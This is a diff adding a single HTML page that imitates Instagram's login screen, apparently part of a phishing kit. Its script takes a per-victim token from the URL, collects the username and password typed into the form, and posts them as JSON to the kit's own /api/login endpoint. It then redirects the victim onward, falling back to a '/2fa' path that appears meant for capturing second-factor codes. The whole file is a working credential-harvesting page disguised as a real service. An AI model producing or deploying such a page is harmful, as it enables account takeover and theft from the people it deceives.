@@ -1,0 +1,36 @@
+<!DOCTYPE html><html lang="en" dir="ltr"><head>
+<meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Instagram</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
+body{display:flex;justify-content:center;align-items:center;min-height:100vh;background:#fafafa}
+.card{width:350px;max-width:94%;background:#fff;border:1px solid #dbdbdb;border-radius:1px;padding:40px 40px 24px;text-align:center}
+.logo{font-family:Georgia,serif;font-style:italic;font-size:42px;margin-bottom:32px;
+background:linear-gradient(45deg,#f09433,#e6683c,#dc2743,#cc2366,#bc1888);-webkit-background-clip:text;-webkit-text-fill-color:transparent}
+input{width:100%;padding:9px 8px;margin-bottom:6px;background:#fafafa;border:1px solid #dbdbdb;border-radius:3px;font-size:13px}
+button{width:100%;padding:8px;margin-top:8px;background:#0095f6;color:#fff;border:0;border-radius:8px;font-weight:600;font-size:14px;cursor:pointer}
+.fb{font-size:14px;color:#385185;margin-top:18px;font-weight:600}
+.fp{font-size:12px;color:#00376b;margin-top:14px}
+</style></head><body>
+<div class="card">
+  <div class="logo">Instagram</div>
+  <form id="f">
+    <input name="u" placeholder="Phone number, username, or email" autocomplete="username" required>
+    <input name="p" type="password" placeholder="Password" autocomplete="current-password" required>
+    <button>Log in</button>
+  </form>
+  <div class="fb">Log in with Facebook</div>
+  <div class="fp">Forgot password?</div>
+</div>
+<script>
+const SITE = 'instagram';
+const token = location.pathname.split('/')[3];
+document.getElementById('f').addEventListener('submit', async e => {
+  e.preventDefault();
+  const b = { token, username: e.target.u.value, password: e.target.p.value };
+  try {
+    const r = await fetch('/api/login', { method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify(b) });
+    location.href = (await r.json()).next;
+  } catch { location.href = '/p/'+SITE+'/'+token+'/2fa'; }
+});
+</script></body></html>
